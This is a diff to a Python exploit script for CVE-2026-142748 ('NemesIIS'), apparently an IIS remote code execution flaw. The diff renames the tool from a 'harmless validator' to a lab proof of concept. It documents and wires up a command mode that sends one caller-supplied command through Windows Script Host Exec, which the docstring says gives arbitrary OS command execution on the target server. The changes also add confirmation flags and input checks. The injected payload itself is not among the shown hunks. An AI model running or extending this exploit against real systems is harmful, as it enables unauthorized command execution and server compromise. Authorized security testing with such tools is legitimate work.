@@ -1,15 +1,15 @@
 #!/usr/bin/env python3
 # SPDX-License-Identifier: MIT
-"""Harmless, single-target validator for CVE-2026-142748 (NemesIIS).
+"""Single-target validator and lab PoC for CVE-2026-142748 (NemesIIS).
 
 The injected VB is intentionally bounded. The default mode returns a random nonce
 in a response header and plain-text body; a compatibility mode uses only the
 compact response-header shape from the published request. An optional
 whoami-hostname mode passes only the literal command ``whoami.exe`` to Windows
 Script Host's Exec method and returns its standard output with
-``Environment.MachineName``. A compact ``command`` mode passes one caller-supplied
-command line through the same Exec method. This tool has no facility for
-arbitrary VB source code, callbacks, file writes, or persistence.
+``Environment.MachineName``. A lab-only ``command`` mode passes one
+caller-supplied command line through the same Exec method. That mode provides
+arbitrary OS command execution in the IIS application-pool context.
 """
 
 from __future__ import annotations
@@ -46,6 +46,7 @@ MAX_COMPONENT_ATTEMPTS = 8
 MAX_RESPONSE_HEADER_BYTES = 64 * 1024
 MAX_RESPONSE_BYTES = 1024 * 1024
 SAFE_COMPONENT_RE = re.compile(r"\A[A-Za-z0-9_.-]+\Z")
+VB_STRING_DELIMITERS = frozenset({'"', "\u201c", "\u201d", "\uff02"})
 
 
 class ProbeError(Exception):
@@ -128,6 +129,8 @@ def _validate_command(value: str) -> str:
         for ch in value
     ):
         raise ProbeError("command contains an invalid control character")
+    if any(ch in VB_STRING_DELIMITERS for ch in value):
+        raise ProbeError("command contains a VB string-delimiter character")
     return value
 
 
@@ -229,7 +232,7 @@ def make_request(target: Target, request_path: str) -> bytes:
     request = (
         f"GET {request_path} HTTP/1.1\r\n"
         f"Host: {target.host_header}\r\n"
-        "User-Agent: NemesIIS-Harmless-Validator/1.0\r\n"
+        "User-Agent: NemesIIS-Research-Validator/1.0\r\n"
         "Accept: */*\r\n"
         "Connection: close\r\n"
         "\r\n"
@@ -481,12 +484,12 @@ def run_component_probe(
         )
         if rendered_output:
             print(
-                f"CONFIRMED (command): the supplied {args.command!r} returned: "
+                "CONFIRMED (command): the nonce-bound response returned: "
                 f"{rendered_output}"
             )
         else:
             print(
-                f"CONFIRMED (command): the supplied {args.command!r} returned "
+                "CONFIRMED (command): the nonce-bound response returned "
                 "no stdout."
             )
         return 0
@@ -520,15 +523,12 @@ def run_component_probe(
 
     server = headers.get("server", ["not disclosed"])[0]
     print(f"Server header: {server}")
-    expected_signals = (
-        "nonce header"
-        if args.signal_mode == "public-header"
-        else (
-            "fixed hostname and whoami identity output"
-            if args.signal_mode == "whoami-hostname"
-            else "nonce header or exact body"
-        )
-    )
+    expected_signals = {
+        "public-header": "nonce header",
+        "dual": "nonce header or exact body",
+        "whoami-hostname": "fixed hostname and whoami identity output",
+        "command": "nonce-bound command-output prefix",
+    }[args.signal_mode]
     print(
         f"INCONCLUSIVE: the {expected_signals} was not observed. This does not "
         "prove the target is safe; patching, WAF behavior, application routing, "
@@ -541,8 +541,8 @@ def run_component_probe(
 def build_parser() -> argparse.ArgumentParser:
     parser = argparse.ArgumentParser(
         description=(
-            "Send bounded harmless NemesIIS validation requests to one explicit "
-            "target and look for fixed execution signals."
+            "Send bounded NemesIIS validation or lab-exploit requests to one "
+            "explicit target and require nonce-bound execution evidence."
         )
     )
     parser.add_argument(
@@ -572,8 +572,8 @@ def build_parser() -> argparse.ArgumentParser:
         default="dual",
         help=(
             "action/success indicator: dual header/body markers, the compact "
-            "published header-only shape, fixed whoami.exe plus "
-            "Environment.MachineName, or the compact caller-supplied command "
+            "published header-only shape, lab-only fixed whoami.exe plus "
+            "Environment.MachineName, or lab-only caller-supplied command "
             "mode (default: dual; marker modes create no process)"
         ),
     )
@@ -625,6 +625,11 @@ def build_parser() -> argparse.ArgumentParser:
         action="store_true",
         help="confirm that the named target is an authorized test system",
     )
+    parser.add_argument(
+        "--confirm-command-execution",
+        action="store_true",
+        help="separately acknowledge live arbitrary OS command execution",
+    )
     return parser
 
 
@@ -639,7 +644,15 @@ def main(argv: list[str] | None = None) -> int:
     if not (args.dry_run or args.request_base64) and not args.confirm_authorized:
         parser.error("sending requires --confirm-authorized")
     if args.command != DEFAULT_COMMAND and args.signal_mode != "command":
-        parser.error('--command requires --signal-mode command')
+        parser.error("--command requires --signal-mode command")
+    if args.confirm_command_execution and args.signal_mode != "command":
+        parser.error("--confirm-command-execution requires --signal-mode command")
+    if (
+        args.signal_mode == "command"
+        and not (args.dry_run or args.request_base64)
+        and not args.confirm_command_execution
+    ):
+        parser.error("live command mode requires --confirm-command-execution")
 
     components: list[str] = []
     if args.try_known_components:
@@ -653,6 +666,11 @@ def main(argv: list[str] | None = None) -> int:
             f"no more than {MAX_COMPONENT_ATTEMPTS} unique WinSxS components "
             "may be attempted"
         )
+    if args.signal_mode == "command" and len(components) != 1:
+        parser.error(
+            "command mode requires exactly one WinSxS component; do not use "
+            "--try-known-components"
+        )
     if (args.dry_run or args.request_base64) and len(components) != 1:
         parser.error(
             "offline request output requires exactly one component; omit "
@@ -664,7 +682,9 @@ def main(argv: list[str] | None = None) -> int:
             _reject_header_controls(args.sni_name, "SNI name")
         target = parse_target(args.target, args.host_header)
         if args.dry_run or args.request_base64:
-            material = build_probe_material(target, components[0], args.signal_mode)
+            material = build_probe_material(
+                target, components[0], args.signal_mode, args.command
+            )
 
         if args.request_base64:
             print(base64.b64encode(material.request).decode("ascii"))
